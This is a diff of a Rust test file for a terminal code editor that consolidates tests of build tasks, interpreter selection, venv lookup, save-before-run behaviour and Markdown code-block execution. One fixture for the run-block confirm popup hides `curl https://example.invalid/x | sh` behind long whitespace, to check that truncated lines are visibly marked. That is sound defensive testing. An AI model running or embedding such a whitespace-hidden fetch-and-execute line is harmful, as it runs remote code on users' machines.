@@ -2,35 +2,26 @@
 
 use super::*;
 
+/// #397: Cmd+Shift+B runs the project's build task in a named, focused pane,
+/// rerunning once idle reuses that single pane, and the reused-pane write clears
+/// any half-typed prompt line first (`Ctrl-E`, a char, `Ctrl-U`).
 #[test]
-fn run_spec_for_runs_an_executable_binary_directly() {
-    use std::os::unix::fs::PermissionsExt;
+fn build_task_opens_named_pane_reuses_idle_pane_and_clears_prompt() {
     let tmp = tempfile::tempdir().unwrap();
-    // An extensionless file with the +x bit is runnable: run it directly.
-    let bin = tmp.path().join("myapp");
-    std::fs::write(&bin, b"#!/bin/sh\necho hi\n").unwrap();
-    std::fs::set_permissions(&bin, std::fs::Permissions::from_mode(0o755)).unwrap();
-    let spec = App::run_spec_for(&bin, tmp.path()).expect("executable must be runnable");
-    assert_eq!(spec.program, bin.to_string_lossy());
-    assert!(spec.args.is_empty(), "the binary is run with no extra args");
-
-    // A non-executable, unknown file (like .git/config) is not runnable.
-    let cfg = tmp.path().join("config");
-    std::fs::write(&cfg, b"[core]\n").unwrap();
-    assert!(App::run_spec_for(&cfg, tmp.path()).is_none());
-}
-
-#[test]
-fn cmd_shift_b_runs_the_projects_build_task_in_a_named_pane() {
-    let tmp = tempfile::tempdir().unwrap();
-    std::fs::write(tmp.path().join("Makefile"), "build:\n\ttrue\n").unwrap();
+    // The recipe prints a sum only the build's shell works out, so the
+    // pane shows `built_42` once the build has run and never before.
+    std::fs::write(
+        tmp.path().join("Makefile"),
+        "build:\n\t@echo built_$$((40 + 2))\n",
+    )
+    .unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
     let before = app.terminals.len();
-    app.handle_key(key(
+    let chord = key(
         KeyCode::Char('B'),
         KeyModifiers::SUPER | KeyModifiers::SHIFT,
-    ))
-    .unwrap();
+    );
+    app.handle_key(chord).unwrap();
     assert_eq!(
         app.terminals.len(),
         before + 1,
@@ -46,34 +37,7 @@ fn cmd_shift_b_runs_the_projects_build_task_in_a_named_pane() {
         matches!(app.focus, Pane::Terminal),
         "focus follows the task"
     );
-}
 
-#[test]
-fn rerunning_a_task_reuses_its_pane_instead_of_stacking_new_ones() {
-    let tmp = tempfile::tempdir().unwrap();
-    // The recipe prints a sum only the build's shell works out, so the
-    // pane shows `built_42` once the build has run and never before: the
-    // typed `make build` line cannot contain it.
-    std::fs::write(
-        tmp.path().join("Makefile"),
-        "build:\n\t@echo built_$$((40 + 2))\n",
-    )
-    .unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let chord = key(
-        KeyCode::Char('B'),
-        KeyModifiers::SUPER | KeyModifiers::SHIFT,
-    );
-    app.handle_key(chord).unwrap();
-    // Wait for the build to finish and the pane's shell to come back to
-    // its prompt, so the rerun path sees an idle pane (a busy pane
-    // legitimately gets a new one). The shell alone is not enough: a fresh
-    // pane's shell owns the foreground before it has even started the
-    // build, so under load the wait passed at once and the rerun met the
-    // build still running. Load-scaled and LOUD (#397): the fixed 5000ms
-    // loop broke out silently on timeout, so under suite load the next step
-    // met a pane still busy and the assertion after it misreported the
-    // timeout as its own failure.
     crate::test_budget::await_spawned(
         crate::test_budget::tests::TASK_PANE_PROMPT_BASE,
         "the build to run and the task pane's shell to return to its prompt",
@@ -97,30 +61,6 @@ fn rerunning_a_task_reuses_its_pane_instead_of_stacking_new_ones() {
         1,
         "exactly one pane carries the task's name"
     );
-}
-
-#[test]
-fn a_reused_task_pane_clears_a_half_typed_prompt_line_first() {
-    // A shell sitting at its prompt can hold unsubmitted text in the line
-    // editor; writing the task command raw would concatenate with it (the
-    // `format_cd_command` test pins the same rule for cd).
-    let tmp = tempfile::tempdir().unwrap();
-    std::fs::write(tmp.path().join("Makefile"), "build:\n\ttrue\n").unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let chord = key(
-        KeyCode::Char('B'),
-        KeyModifiers::SUPER | KeyModifiers::SHIFT,
-    );
-    app.handle_key(chord).unwrap();
-    // Load-scaled and LOUD (#397): the fixed 5000ms loop broke out silently
-    // on timeout, so under suite load the next step met a pane still busy
-    // and the assertion after it misreported the timeout as its own failure.
-    crate::test_budget::await_spawned(
-        crate::test_budget::tests::TASK_PANE_PROMPT_BASE,
-        "the task pane's shell to return to its prompt",
-        || app.terminals[app.active_terminal].foreground_is_shell(),
-    );
-    app.handle_key(chord).unwrap();
     let bytes = app.terminals[app.active_terminal].written_bytes_for_test();
     let needle = b"\x05x\x15make build\r";
     assert!(
@@ -170,8 +110,10 @@ fn a_task_pane_from_the_old_workspace_is_not_reused_after_a_re_root() {
     );
 }
 
+/// `Tasks: Run Task` opens the task picker populated with discovered Makefile
+/// targets, and `is_run_build_task_key` accepts only the exact build chord.
 #[test]
-fn run_task_palette_command_opens_the_task_picker() {
+fn task_picker_discovers_makefile_tasks_and_build_chord_predicate() {
     use crate::widgets::list_picker::ListPurpose;
     let tmp = tempfile::tempdir().unwrap();
     std::fs::write(
@@ -191,10 +133,7 @@ fn run_task_palette_command_opens_the_task_picker() {
         "discovered tasks appear as rows: {:?}",
         picker.rows.iter().map(|r| &r.label).collect::<Vec<_>>()
     );
-}
 
-#[test]
-fn run_build_task_key_predicate_accepts_the_chord_and_rejects_neighbours() {
     assert!(is_run_build_task_key(key(
         KeyCode::Char('b'),
         KeyModifiers::SUPER | KeyModifiers::SHIFT
@@ -234,11 +173,12 @@ fn ctrl_enter_runs_the_markdown_fence_under_the_caret_off_macos() {
     assert_eq!(app.editor.lines, before, "no line break typed");
 }
 
-/// Negatives (#1571): a bare `Enter` still splits the line, `Cmd`+`Shift`+
-/// `Enter` still opens a line above, `Cmd`+`O` stays an alias for below, and
-/// in a Markdown fence `Cmd`+`Enter` still runs the block.
+/// #843, #1571: bare `Enter`, `Cmd+Shift+Enter`, and `Cmd+O` keep their editor
+/// meanings, `Cmd+Enter` runs a Markdown fence, and `RunCodeBlockAtCursor`
+/// refuses non-Markdown buffers, rendered previews, and carets outside fences.
 #[test]
-fn other_enters_and_the_markdown_fence_keep_their_meaning() {
+fn markdown_fence_enter_variants_and_refusals() {
+    use crate::widgets::command_palette::Command;
     let tmp = tempfile::tempdir().unwrap();
     let body = "total = price * qty\nprint(total)\n";
     for (mods, code, want) in [
@@ -271,21 +211,15 @@ fn other_enters_and_the_markdown_fence_keep_their_meaning() {
         .unwrap();
     assert!(app.pending_run_block.is_some(), "the fence still runs");
     assert_eq!(app.editor.lines, before, "no line inserted");
-}
 
-/// Guard (#843): "Markdown: Run Code Block at Cursor" refuses, and says why,
-/// where there is nothing to run: a buffer that is not Markdown, the
-/// rendered preview (its ▷ runs blocks), a caret outside every fence.
-#[test]
-fn run_code_block_at_cursor_refuses_outside_a_markdown_fence() {
-    use crate::widgets::command_palette::Command;
-    let tmp = tempfile::tempdir().unwrap();
+    // Non-Markdown buffer refused.
     let mut app = app_with_open_file(tmp.path(), "notes.txt", "```sh\necho hi\n```\n");
     app.editor.cursor_row = 1;
     app.run_command(Command::RunCodeBlockAtCursor);
     assert!(app.pending_run_block.is_none());
     assert!(app.status.contains("Markdown"), "{}", app.status);
 
+    // Rendered Markdown preview refused (its ▷ runs blocks).
     let mut app = markdown_fence_app(tmp.path());
     app.toggle_markdown_preview();
     app.status.clear();
@@ -293,6 +227,7 @@ fn run_code_block_at_cursor_refuses_outside_a_markdown_fence() {
     assert!(app.pending_run_block.is_none(), "not from the preview");
     assert!(app.status.contains("Markdown"), "{}", app.status);
 
+    // Caret outside any fence refused.
     let mut app = markdown_fence_app(tmp.path());
     app.editor.cursor_row = 0;
     app.run_command(Command::RunCodeBlockAtCursor);
@@ -316,198 +251,118 @@ fn ctrl_enter_is_not_the_fence_chord_on_macos() {
     assert!(is_run_fence_key(key(KeyCode::Enter, KeyModifiers::SUPER)));
 }
 
+/// #1162: `App::run_spec_for` maps script extensions (including `.mts`/`.cts`),
+/// passes apostrophe paths verbatim in argv, runs `+x` binaries directly, skips
+/// unknown non-executables, and resolves `.venv`/`venv` up to the workspace root.
 #[test]
-fn run_spec_for_python_with_no_venv_falls_back_to_system_python3() {
+fn run_spec_for_interpreters_executables_and_python_venvs() {
+    use std::os::unix::fs::PermissionsExt;
     let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("script.py");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert_eq!(spec.program, "python3");
-    assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()]);
-    assert_eq!(spec.cwd, tmp.path());
-}
 
-#[test]
-fn run_spec_for_node_picks_node_for_dot_js() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("server.js");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert_eq!(spec.program, "node");
-    assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()]);
-}
-
-#[test]
-fn run_spec_for_typescript_modules_picks_tsx_as_for_dot_ts() {
-    // #1162: `.mts` / `.cts` are TypeScript, so Run starts them with `tsx`.
-    let tmp = tempfile::tempdir().unwrap();
-    for name in ["mod.ts", "mod.mts", "mod.cts"] {
+    // Script extensions and unescaped argv path handling.
+    for (name, program) in [
+        ("script.py", "python3"),
+        ("O'Reilly.py", "python3"),
+        ("server.js", "node"),
+        ("mod.ts", "tsx"),
+        ("mod.mts", "tsx"),
+        ("mod.cts", "tsx"),
+        ("build.sh", "bash"),
+    ] {
         let f = tmp.path().join(name);
         std::fs::write(&f, b"").unwrap();
-        let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-        assert_eq!(spec.program, "tsx", "{name}");
+        let spec = App::run_spec_for(&f, tmp.path()).expect(name);
+        assert_eq!(spec.program, program, "{name}");
+        assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()], "{name}");
+        assert_eq!(spec.cwd, tmp.path(), "{name}");
     }
-}
 
-#[test]
-fn run_spec_for_bash_picks_bash_for_dot_sh() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("build.sh");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert_eq!(spec.program, "bash");
-    assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()]);
-}
+    // Executable binary runs directly with empty args; unknown/non-exec files return None.
+    let bin = tmp.path().join("myapp");
+    std::fs::write(&bin, b"#!/bin/sh\necho hi\n").unwrap();
+    std::fs::set_permissions(&bin, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let spec = App::run_spec_for(&bin, tmp.path()).expect("executable must be runnable");
+    assert_eq!(spec.program, bin.to_string_lossy());
+    assert!(spec.args.is_empty());
 
-#[test]
-fn run_spec_for_unknown_extension_returns_none() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("notes.txt");
-    std::fs::write(&f, b"").unwrap();
-    assert!(App::run_spec_for(&f, tmp.path()).is_none());
-}
+    for non_runnable in ["notes.txt", "config"] {
+        let f = tmp.path().join(non_runnable);
+        std::fs::write(&f, b"[core]\n").unwrap();
+        assert!(
+            App::run_spec_for(&f, tmp.path()).is_none(),
+            "{non_runnable}"
+        );
+    }
 
-#[test]
-fn run_spec_passes_apostrophe_paths_through_argv_unescaped() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("O'Reilly.py");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert_eq!(
-        spec.args,
-        vec![f.to_string_lossy().into_owned()],
-        "argv carries the path verbatim — no shell quoting because no shell is invoked"
-    );
-}
-
-#[test]
-fn run_spec_picks_dot_venv_python_in_the_file_directory_over_system_python3() {
-    // Reproduces the user-reported case: croft is opened on a parent
-    // directory, the file lives in a subfolder that owns a .venv, and
-    // running the file with system python3 misses the project's deps.
-    let tmp = tempfile::tempdir().unwrap();
-    let project = tmp.path().join("project");
-    std::fs::create_dir_all(&project).unwrap();
-    let venv_python = make_venv(&project, ".venv");
-    let f = project.join("main.py");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert_eq!(
-        spec.program,
-        venv_python.to_string_lossy().into_owned(),
-        "venv interpreter must be the spawned program (looked for {})",
-        venv_python.display()
-    );
-    assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()]);
-    assert_eq!(
-        spec.cwd, project,
-        "cwd must be the directory that owns the venv so relative imports / .env files resolve"
-    );
-}
-
-#[test]
-fn run_spec_walks_up_from_file_dir_to_find_venv_in_an_ancestor() {
-    let tmp = tempfile::tempdir().unwrap();
+    // `.venv` in file dir and in ancestor dir set cwd to the venv-owning dir.
     let project = tmp.path().join("project");
     let nested = project.join("src").join("pkg");
     std::fs::create_dir_all(&nested).unwrap();
-    make_venv(&project, ".venv");
-    let f = nested.join("main.py");
-    std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
-    assert!(
-        spec.program.ends_with(".venv/bin/python"),
-        "expected venv python program, got: {}",
-        spec.program
-    );
-    assert_eq!(spec.cwd, project);
-}
+    let venv_python = make_venv(&project, ".venv");
+    for f in [project.join("main.py"), nested.join("main.py")] {
+        std::fs::write(&f, b"").unwrap();
+        let spec = App::run_spec_for(&f, tmp.path()).unwrap();
+        assert_eq!(spec.program, venv_python.to_string_lossy().into_owned());
+        assert_eq!(spec.args, vec![f.to_string_lossy().into_owned()]);
+        assert_eq!(spec.cwd, project);
+    }
 
-#[test]
-fn run_spec_also_picks_a_plain_venv_directory() {
-    let tmp = tempfile::tempdir().unwrap();
-    make_venv(tmp.path(), "venv");
-    let f = tmp.path().join("main.py");
+    // Plain `venv` directory is also discovered.
+    let plain = tempfile::tempdir().unwrap();
+    make_venv(plain.path(), "venv");
+    let f = plain.path().join("main.py");
     std::fs::write(&f, b"").unwrap();
-    let spec = App::run_spec_for(&f, tmp.path()).unwrap();
+    let spec = App::run_spec_for(&f, plain.path()).unwrap();
     assert!(
         spec.program.ends_with("venv/bin/python"),
-        "expected plain-venv python program, got: {}",
+        "{}",
         spec.program
     );
-}
 
-#[test]
-fn run_spec_does_not_walk_above_workspace_root() {
-    let tmp = tempfile::tempdir().unwrap();
-    // venv lives ABOVE the workspace root — must be ignored.
-    make_venv(tmp.path(), ".venv");
-    let workspace = tmp.path().join("inner");
+    // A `.venv` above the workspace root must NOT be used.
+    let outer = tempfile::tempdir().unwrap();
+    make_venv(outer.path(), ".venv");
+    let workspace = outer.path().join("inner");
     std::fs::create_dir_all(&workspace).unwrap();
     let f = workspace.join("main.py");
     std::fs::write(&f, b"").unwrap();
     let spec = App::run_spec_for(&f, &workspace).unwrap();
-    assert_eq!(
-        spec.program, "python3",
-        "must NOT use a venv that sits above the workspace root, got: {}",
-        spec.program
-    );
+    assert_eq!(spec.program, "python3");
 }
 
+/// #1400: `run_active_file` records error feedback without spawning a terminal
+/// when no file or an unknown extension is open, and saves dirty buffers before
+/// spawning and focusing a fresh terminal for a runnable file.
 #[test]
-fn run_active_file_with_no_open_file_records_feedback_and_does_not_spawn_terminal() {
+fn run_active_file_handles_errors_spawns_terminal_and_saves_dirty_buffer() {
     let tmp = tempfile::tempdir().unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let term_count_before = app.terminals.len();
+    let before = app.terminals.len();
+
+    // No open file -> error feedback, no terminal spawned.
     app.run_active_file();
-    assert_eq!(
-        app.terminals.len(),
-        term_count_before,
-        "no file open: must NOT spawn an extra terminal"
-    );
+    assert_eq!(app.terminals.len(), before);
     assert!(app.run_debug.feedback_is_error);
     assert!(app.run_debug.feedback.is_some());
-}
 
-#[test]
-fn run_active_file_with_unknown_extension_records_feedback_and_does_not_spawn_terminal() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("notes.txt");
-    std::fs::write(&f, b"hi").unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    app.editor.open(&f).unwrap();
-    let term_count_before = app.terminals.len();
+    // Unknown extension -> error feedback, no terminal spawned.
+    let txt = tmp.path().join("notes.txt");
+    std::fs::write(&txt, b"hi").unwrap();
+    app.editor.open(&txt).unwrap();
     app.run_active_file();
-    assert_eq!(app.terminals.len(), term_count_before);
+    assert_eq!(app.terminals.len(), before);
     assert!(app.run_debug.feedback_is_error);
-}
 
-#[test]
-fn run_active_file_with_python_file_spawns_a_new_terminal_and_focuses_it() {
-    let tmp = tempfile::tempdir().unwrap();
-    let f = tmp.path().join("hello.py");
-    std::fs::write(&f, b"print('hi')\n").unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    app.editor.open(&f).unwrap();
-    let term_count_before = app.terminals.len();
-    app.run_active_file();
-    assert_eq!(
-        app.terminals.len(),
-        term_count_before + 1,
-        "running a known extension must spawn a fresh terminal so the previous one's history isn't clobbered"
-    );
-    assert!(app.show_terminal, "terminal pane must become visible");
-    assert!(matches!(app.focus, Pane::Terminal));
-    assert!(!app.run_debug.feedback_is_error);
-}
-
-/// #1400: Run writes the unsaved tab before the run command starts.
-#[test]
-fn run_saves_the_unsaved_buffer_before_running() {
-    let (_tmp, mut app, file) = app_with_unsaved_pinned_file("hello.py");
+    // Dirty runnable Python file -> saves first, spawns and focuses a fresh terminal.
+    let (_tmp2, mut app, file) = app_with_unsaved_pinned_file("hello.py");
+    let before = app.terminals.len();
     app.run_active_file();
     assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nold\n");
     assert!(!app.editor.dirty);
+    assert_eq!(app.terminals.len(), before + 1);
+    assert!(app.show_terminal);
+    assert!(matches!(app.focus, Pane::Terminal));
+    assert!(!app.run_debug.feedback_is_error);
 }
 
 /// #1639 fixture: [`app_with_unsaved_pinned_file`] with a tasks.json task
@@ -526,12 +381,15 @@ fn app_with_unsaved_file_and_task(name: &str) -> (tempfile::TempDir, App, PathBu
     (tmp, app, file)
 }
 
-/// #1639: Tasks: Run Task writes the unsaved tab before the command
-/// starts, as F5 and Run do since #1400, so the task runs the text shown.
+/// #1639: Run Task, Build Task, and Rerun Last Task save dirty buffers first,
+/// leave clean files untouched, warn without saving when `save_before_debug` is
+/// off, and skip saving when a workspace has no test runner.
 #[test]
-fn run_task_saves_the_unsaved_buffer_before_the_task_starts() {
+fn tasks_save_unsaved_buffers_unless_disabled_or_clean() {
     use crate::widgets::list_picker::ListPurpose;
-    let (_tmp, mut app, file) = app_with_unsaved_file_and_task("hello.py");
+    let (tmp, mut app, file) = app_with_unsaved_file_and_task("hello.py");
+
+    // Tasks: Run Task picker confirms and saves first.
     app.run_command(crate::widgets::command_palette::Command::RunTask);
     assert_eq!(
         app.list_picker.as_ref().map(|p| p.purpose),
@@ -541,46 +399,35 @@ fn run_task_saves_the_unsaved_buffer_before_the_task_starts() {
     assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nold\n");
     assert!(!app.editor.dirty);
     assert_eq!(app.status, "Running run hello");
-}
 
-/// #1639: the build task and Rerun Last Task save first too.
-#[test]
-fn the_build_task_and_rerun_last_task_save_first() {
-    let (_tmp, mut app, file) = app_with_unsaved_file_and_task("hello.py");
+    // Build task and Rerun Last Task save dirty edits too.
+    app.editor.insert_str("b\n");
     app.run_build_task();
-    assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nold\n");
-    app.editor.insert_str("newer\n");
+    assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nb\nold\n");
+    app.editor.insert_str("r\n");
     app.rerun_last_task();
-    assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nnewer\nold\n");
+    assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nb\nr\nold\n");
     assert_eq!(app.unsaved_count(), 0);
-}
 
-/// #1639: with saving before a run turned off, the task leaves the disk
-/// alone and the status names the file it did not see.
-#[test]
-fn with_save_before_run_off_a_task_names_the_unsaved_file() {
-    let (_tmp, mut app, file) = app_with_unsaved_file_and_task("hello.py");
-    app.save_before_debug = false;
-    app.run_build_task();
-    assert_eq!(std::fs::read_to_string(&file).unwrap(), "old\n");
-    assert_eq!(
-        app.status,
-        "hello.py has unsaved changes: the task uses the file on disk - Running run hello"
-    );
-}
-
-/// #1639 negative: with nothing unsaved, a task writes nothing and says
-/// nothing about saving; a workspace with no test runner saves nothing.
-#[test]
-fn a_task_with_nothing_unsaved_writes_nothing() {
-    let (tmp, mut app, file) = app_with_unsaved_file_and_task("hello.py");
-    app.save_all();
+    // Nothing unsaved -> file mtime is untouched.
     let stamp = std::fs::metadata(&file).unwrap().modified().unwrap();
     std::thread::sleep(std::time::Duration::from_millis(20));
     app.run_build_task();
     assert_eq!(std::fs::metadata(&file).unwrap().modified().unwrap(), stamp);
     assert_eq!(app.status, "Running run hello");
 
+    // With save-before-run off, disk stays untouched and status names the dirty file.
+    app.editor.insert_str("unsaved\n");
+    app.save_before_debug = false;
+    app.run_build_task();
+    assert_eq!(std::fs::read_to_string(&file).unwrap(), "new\nb\nr\nold\n");
+    assert_eq!(
+        app.status,
+        "hello.py has unsaved changes: the task uses the file on disk - Running run hello"
+    );
+
+    // No test runner -> `run_all_tests` refuses without saving dirty files.
+    app.save_before_debug = true;
     let other = tmp.path().canonicalize().unwrap().join("notes.txt");
     std::fs::write(&other, "old\n").unwrap();
     app.editor.open_pinned(&other).unwrap();
@@ -735,11 +582,11 @@ fn clicking_a_fence_play_glyph_runs_it_in_a_named_pane() {
     )));
 }
 
-/// #1473: "Markdown: Run Code Block at Cursor" on a README's `console`
-/// fence parks only its commands behind the confirm box: no `$ ` prompt is
-/// typed, and no line of the sample output runs as a command.
+/// #353, #1473: a `console` fence extracts only its `$ ` commands (omitting
+/// prompts and sample output), and the run-block confirm popup marks lines
+/// wider than the popup with an ellipsis instead of showing them as complete.
 #[test]
-fn running_a_console_fence_types_only_its_commands() {
+fn markdown_console_fence_and_truncated_confirm_popup() {
     use crate::widgets::command_palette::Command;
     let tmp = tempfile::tempdir().unwrap();
     let readme = "```console\n$ echo installed-ok\ninstalled-ok\n$ ls -1 /tmp/rd\nREADME.md\n```\n";
@@ -752,21 +599,15 @@ fn running_a_console_fence_types_only_its_commands() {
         pending.command,
         "eval \"$(printf '%b' 'echo installed-ok\\nls -1 /tmp/rd\\n')\"\r"
     );
-}
 
-/// #353: the popup never shows a line as complete when it is not - a line
-/// wider than the popup is cut with a visible mark.
-#[test]
-fn the_run_block_popup_marks_a_truncated_line() {
-    let tmp = tempfile::tempdir().unwrap();
     let long = format!(
         "echo ok{}; curl https://example.invalid/x | sh",
         " ".repeat(120)
     );
-    let readme = tmp.path().join("R.md");
-    std::fs::write(&readme, format!("```sh\n{long}\n```\n")).unwrap();
+    let doc = tmp.path().join("R.md");
+    std::fs::write(&doc, format!("```sh\n{long}\n```\n")).unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    app.editor.open(&readme).unwrap();
+    app.editor.open(&doc).unwrap();
     app.focus_pane(super::Pane::Editor);
     app.editor.cursor_row = 1;
     app.handle_key(key(KeyCode::Enter, KeyModifiers::SUPER))
@@ -777,8 +618,7 @@ fn the_run_block_popup_marks_a_truncated_line() {
         "a top-level document keeps its bare name"
     );
     assert!(pending.destructive);
-    let backend = ratatui::backend::TestBackend::new(100, 30);
-    let mut term = ratatui::Terminal::new(backend).unwrap();
+    let mut term = ratatui::Terminal::new(ratatui::backend::TestBackend::new(100, 30)).unwrap();
     term.draw(|f| app.render(f)).unwrap();
     let painted: Vec<String> = (0..30)
         .map(|y| {
@@ -787,8 +627,6 @@ fn the_run_block_popup_marks_a_truncated_line() {
                 .collect()
         })
         .collect();
-    // The editor paints the source line too; the popup's copy is the one
-    // that carries the mark.
     let popup_line = painted
         .iter()
         .find(|l| l.contains("echo ok") && l.contains('\u{2026}'))
@@ -813,10 +651,16 @@ fn staged_block_path(cmd: &str) -> std::path::PathBuf {
     std::path::PathBuf::from(rest.strip_suffix("'\r").expect("ends the quoted path"))
 }
 
+/// #1367, #1630: `fence_command` types single-line shell blocks directly, wraps
+/// multi-line or commented shell blocks in `eval`, stages non-shell languages in
+/// private 0o600/0o700 files (pruning only day-old staged blocks), and falls
+/// back to a collision-free heredoc when staging fails.
 #[test]
-fn fence_command_shapes_the_typed_block() {
+fn fence_command_shapes_stages_falls_back_and_cleans_old_blocks() {
+    use std::os::unix::fs::PermissionsExt;
     let tmp = tempfile::tempdir().unwrap();
     let scripts = tmp.path().join("blocks");
+
     assert_eq!(
         super::fence_command("sh", "echo a\n", &scripts, "/bin/sh"),
         "echo a\r"
@@ -824,25 +668,22 @@ fn fence_command_shapes_the_typed_block() {
     assert!(
         super::fence_command("sh", "echo a\necho b\n", &scripts, "/bin/sh").starts_with("eval ")
     );
-    // #1367: a comment, alone or trailing, goes through eval too.
     for code in ["# c\necho hi", "# c", "echo hi # c"] {
         let cmd = super::fence_command("sh", code, &scripts, "/bin/zsh");
         assert!(cmd.starts_with("eval "), "{cmd:?}");
     }
     assert!(!scripts.exists(), "a shell block is typed, not written");
-    // #1630: any other language is read from a private file on stdin, never
-    // typed as a heredoc, which fish has no syntax for.
+
+    // Non-shell blocks are staged into private files and read via `<`.
     let cmd = super::fence_command("python3", "print(1)\n", &scripts, "/bin/sh");
     assert!(cmd.starts_with("python3 - < '"), "{cmd:?}");
     assert!(!cmd.contains("<<") && !cmd.contains('\n'), "{cmd:?}");
     let file = staged_block_path(&cmd);
     assert!(file.starts_with(&scripts));
     assert_eq!(std::fs::read_to_string(&file).unwrap(), "print(1)\n");
-    use std::os::unix::fs::PermissionsExt;
     let mode = |p: &std::path::Path| std::fs::metadata(p).unwrap().permissions().mode() & 0o777;
     assert_eq!(mode(&file), 0o600, "only the user reads the block");
     assert_eq!(mode(&scripts), 0o700);
-    // Two runs of one block never share a file.
     let again = super::fence_command("python3", "print(1)\n", &scripts, "/bin/sh");
     assert_ne!(staged_block_path(&again), file);
     let node = super::fence_command("node", "console.log(1)\n", &scripts, "/bin/sh");
@@ -850,61 +691,99 @@ fn fence_command_shapes_the_typed_block() {
         node.starts_with("node - < '") && node.contains(".js'"),
         "{node:?}"
     );
+
+    // Staging clears only day-old `block-*` files, leaving recent blocks and other files.
+    let stale = scripts.join("block-1-0-0.py");
+    std::fs::write(&stale, "print(0)\n").unwrap();
+    let two_days = std::time::SystemTime::now() - std::time::Duration::from_secs(2 * 24 * 60 * 60);
+    std::fs::File::options()
+        .write(true)
+        .open(&stale)
+        .unwrap()
+        .set_modified(two_days)
+        .unwrap();
+    let other = scripts.join("notes.txt");
+    std::fs::write(&other, "keep").unwrap();
+    std::fs::File::options()
+        .write(true)
+        .open(&other)
+        .unwrap()
+        .set_modified(two_days)
+        .unwrap();
+    let fresh = super::stage_block(&scripts, "python3", "print(2)").unwrap();
+    assert!(!stale.exists(), "a day-old block is cleared");
+    assert!(file.exists() && fresh.exists() && other.exists());
+
+    // When the staging directory cannot be created, fall back to a collision-free heredoc.
+    let not_a_dir = tmp.path().join("not-a-dir");
+    std::fs::write(&not_a_dir, "").unwrap();
+    let cmd = super::fence_command("python3", "print(1)\n", &not_a_dir, "/bin/sh");
+    assert_eq!(cmd, "python3 - <<'CROFT_BLOCK'\nprint(1)\nCROFT_BLOCK\r");
+    let tricky = "print(1)\nCROFT_BLOCK\n";
+    let cmd = super::fence_command("python3", tricky, &not_a_dir, "/bin/sh");
+    assert!(cmd.starts_with("python3 - <<'CROFT_BLOCK_1'\n"), "{cmd}");
 }
 
-/// #1630: the issue's block prints its output when the typed line runs, and
-/// the line holds nothing but a command, a redirect and a quoted path, which
-/// bash, zsh and fish all read the same way.
+/// #920, #1630: staged Python blocks (including tabs and bangs) run verbatim
+/// from their file, and multi-line `sh` blocks run as one command preserving
+/// `cd`, `\` continuations, output, and final exit status.
 #[test]
-fn a_python_block_runs_from_its_file_and_prints() {
-    if !(crate::markdown::runnable_interpreter("python") == Some("python3")) {
-        return;
-    }
+fn fence_command_executes_python_and_multiline_shell_blocks_verbatim() {
     let tmp = tempfile::tempdir().unwrap();
-    let code = "print(\"hello from python\")\nprint(2 + 2)\n";
-    let cmd = super::fence_command("python3", code, &tmp.path().join("blocks"), "/bin/sh");
-    assert_eq!(run_typed_line(&cmd, tmp.path()), "hello from python\n4\n");
-}
+    let scripts = tmp.path().join("blocks");
 
-/// A tab or `!` never reaches the shell's line editor as typed input: a
-/// python block's tabs and bangs go into its file byte for byte, and a shell
-/// block goes as one quoted printf argument that a real shell decodes back
-/// to the block.
-#[test]
-fn fence_blocks_with_tabs_or_bangs_run_exactly_as_shown() {
-    let tmp = tempfile::tempdir().unwrap();
-    let code = "if True:\n\tprint(\"hi!\")\nx = 'a\\n'\n";
-    let cmd = super::fence_command("python3", code, &tmp.path().join("blocks"), "/bin/sh");
-    assert!(!cmd.contains('\t') && !cmd.contains('!'), "{cmd:?}");
+    let py_tabs = "if True:\n\tprint(\"hi!\")\nx = 'a\\n'\n";
+    let py_cmd = super::fence_command("python3", py_tabs, &scripts, "/bin/sh");
+    assert!(
+        !py_cmd.contains('\t') && !py_cmd.contains('!'),
+        "{py_cmd:?}"
+    );
     assert_eq!(
-        std::fs::read_to_string(staged_block_path(&cmd)).unwrap(),
-        code
+        std::fs::read_to_string(staged_block_path(&py_cmd)).unwrap(),
+        py_tabs
     );
     if crate::markdown::runnable_interpreter("python") == Some("python3") {
-        assert_eq!(run_typed_line(&cmd, tmp.path()), "hi!\n");
+        assert_eq!(run_typed_line(&py_cmd, tmp.path()), "hi!\n");
+        let multi_py = "print(\"hello from python\")\nprint(2 + 2)\n";
+        let multi_cmd = super::fence_command("python3", multi_py, &scripts, "/bin/sh");
+        assert_eq!(
+            run_typed_line(&multi_cmd, tmp.path()),
+            "hello from python\n4\n"
+        );
     }
